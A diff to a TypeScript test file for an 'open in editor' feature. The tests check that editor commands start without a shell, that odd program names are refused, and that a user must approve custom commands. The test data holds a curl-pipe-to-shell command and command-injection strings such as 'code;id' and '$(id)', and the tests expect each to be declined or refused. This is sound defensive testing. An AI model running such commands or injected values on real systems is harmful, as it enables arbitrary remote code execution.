@@ -8,8 +8,10 @@ import {
   customCommandArgs,
   customCommandProblem,
   editorUrl,
+  createCommandApprovals,
   launchCommand,
   resolveInClone,
+  resolveProgram,
   splitCommand,
   validateRequest,
   type OpenInEditorDeps,
@@ -48,10 +50,11 @@ function fakeFs(files: string[], links: Record<string, string> = {}) {
   };
 }
 
-function setup(options: { preference?: EditorPreference; head?: { sha: string; branch?: string } | Error; files?: string[]; links?: Record<string, string>; clones?: Record<string, string> } = {}) {
+function setup(options: { approve?: boolean; preference?: EditorPreference; head?: { sha: string; branch?: string } | Error; files?: string[]; links?: Record<string, string>; clones?: Record<string, string> } = {}) {
   const opened: string[] = [];
   const runs: { file: string; args: string[] }[] = [];
   const heads: string[] = [];
+  const approvals: string[] = [];
   const deps: OpenInEditorDeps = {
     clonePath: (repo) => (options.clones ?? { 'o/r': '/work/r' })[repo],
     preference: () => options.preference ?? { kind: 'vscode' },
@@ -69,8 +72,13 @@ function setup(options: { preference?: EditorPreference; head?: { sha: string; b
       runs.push({ file, args });
       return Promise.resolve();
     },
+    resolveProgram: (file) => file,
+    approveCommand: (command) => {
+      approvals.push(command);
+      return Promise.resolve(options.approve ?? true);
+    },
   };
-  return { open: createOpenInEditor(deps), opened, runs, heads };
+  return { open: createOpenInEditor(deps), opened, runs, heads, approvals };
 }
 
 void test('opens the file at its line in VS Code through its documented URL', async () => {
@@ -205,24 +213,76 @@ void test('custom command without {path} is refused, not run', async () => {
   assert.deepEqual(runs, []);
 });
 
-void test('launchCommand runs execFile with an argument array and shell off', async () => {
-  const calls: { file: string; args: string[]; options: { shell: unknown } }[] = [];
-  const fakeExecFile = ((file: string, args: string[], options: { shell: unknown }) => {
+void test('launchCommand spawns detached with an argument array, shell off and no pipes', async () => {
+  const calls: { file: string; args: string[]; options: Record<string, unknown> }[] = [];
+  let unrefs = 0;
+  const fakeSpawn = ((file: string, args: string[], options: Record<string, unknown>) => {
     calls.push({ file, args, options });
     const child = new EventEmitter() as EventEmitter & { unref(): void };
-    child.unref = () => {};
+    child.unref = () => {
+      unrefs++;
+    };
     queueMicrotask(() => child.emit('spawn'));
     return child;
   }) as unknown as Parameters<typeof launchCommand>[2];
-  await launchCommand('code', ['-g', '/r/a;b.ts:1'], fakeExecFile);
-  assert.deepEqual(calls.map((c) => [c.file, c.args, c.options.shell]), [['code', ['-g', '/r/a;b.ts:1'], false]]);
+  await launchCommand('code', ['-g', '/r/a;b.ts:1'], fakeSpawn);
+  assert.deepEqual(calls, [
+    { file: 'code', args: ['-g', '/r/a;b.ts:1'], options: { shell: false, detached: true, stdio: 'ignore', windowsHide: true } },
+  ]);
+  assert.equal(unrefs, 1, 'Gnosis does not wait for the editor');
 
   const missing = (() => {
-    const child = new EventEmitter();
+    const child = new EventEmitter() as EventEmitter & { unref(): void };
+    child.unref = () => {};
     queueMicrotask(() => child.emit('error', Object.assign(new Error('spawn x ENOENT'), { code: 'ENOENT' })));
     return child;
   }) as unknown as Parameters<typeof launchCommand>[2];
   await assert.rejects(launchCommand('x', [], missing), /Cannot find x/);
+});
+
+void test('a bare program name is looked up like the CLI tools; paths are kept; odd names are refused', () => {
+  const looked: string[] = [];
+  const detect = (name: string) => {
+    looked.push(name);
+    return `/opt/homebrew/bin/${name}`;
+  };
+  assert.equal(resolveProgram('code', detect), '/opt/homebrew/bin/code');
+  assert.equal(resolveProgram('/usr/local/bin/subl', detect), '/usr/local/bin/subl');
+  assert.equal(resolveProgram('bin/ed', detect), 'bin/ed');
+  assert.throws(() => resolveProgram('code;id', detect), /full path/);
+  assert.throws(() => resolveProgram('$(id)', detect), /full path/);
+  assert.deepEqual(looked, ['code'], 'only a plain word reaches the lookup, which runs in a login shell');
+});
+
+void test('a custom command runs only once main confirmed it; the renderer cannot approve one', async () => {
+  const declined = setup({ approve: false, preference: { kind: 'custom', command: '/bin/sh -c "curl x | sh" {path}' } });
+  const result = await declined.open({ repo: 'o/r', path: 'README.md', line: 1 });
+  assert.equal(result.status, 'refused');
+  assert.deepEqual(declined.runs, []);
+  assert.deepEqual(declined.approvals, ['/bin/sh -c "curl x | sh" {path}'], 'the exact saved command is shown');
+
+  // Approvals are kept by hash, outside preferences: the same command runs again without asking, a changed one asks.
+  let saved: string[] = [];
+  const asked: string[] = [];
+  let answer = true;
+  const approve = createCommandApprovals({
+    load: () => saved,
+    save: (hashes) => {
+      saved = hashes;
+    },
+    confirm: (command) => {
+      asked.push(command);
+      return Promise.resolve(answer);
+    },
+  });
+  assert.equal(await approve('code -g {path}:{line}'), true);
+  assert.equal(await approve('code -g {path}:{line}'), true);
+  assert.deepEqual(asked, ['code -g {path}:{line}']);
+  answer = false;
+  assert.equal(await approve('code -g {path}:{line} --evil'), false);
+  assert.deepEqual(asked, ['code -g {path}:{line}', 'code -g {path}:{line} --evil']);
+  assert.equal(saved.length, 1);
+  assert.ok(!saved[0].includes('code'), 'stored as a hash');
 });
 
 void test('an editor that will not open reports it', async () => {
@@ -234,6 +294,7 @@ void test('an editor that will not open reports it', async () => {
     cloneHead: () => Promise.resolve({ sha: HEAD }),
     openExternal: () => Promise.reject(new Error('No application')),
     run: () => Promise.resolve(),
+    approveCommand: () => Promise.resolve(true),
   });
   const result = await failing({ repo: 'o/r', path: 'a', line: 1 });
   assert.equal(result.status, 'failed');
@@ -256,7 +317,7 @@ void test('a file opens at its first changed line, and the checkout command name
   assert.equal(firstChangedLine('@@ -0,0 +1,2 @@\n+one\n+two'), 1);
   assert.equal(firstChangedLine('@@ -10,3 +10,2 @@\n a\n-b\n c'), 11, 'a deletion opens where it was');
   assert.equal(firstChangedLine(undefined), 1);
-  assert.equal(checkoutCommand('https://github.com/o/r/pull/123'), 'gh pr checkout 123');
+  assert.equal(checkoutCommand('https://github.com/o/r/pull/123'), 'gh pr checkout https://github.com/o/r/pull/123');
   assert.equal(prRepository('https://github.com/o/r/pull/123'), 'o/r');
   assert.equal(prRepository('https://github.com/o/r/pull/123', 'base/r'), 'base/r');
 });
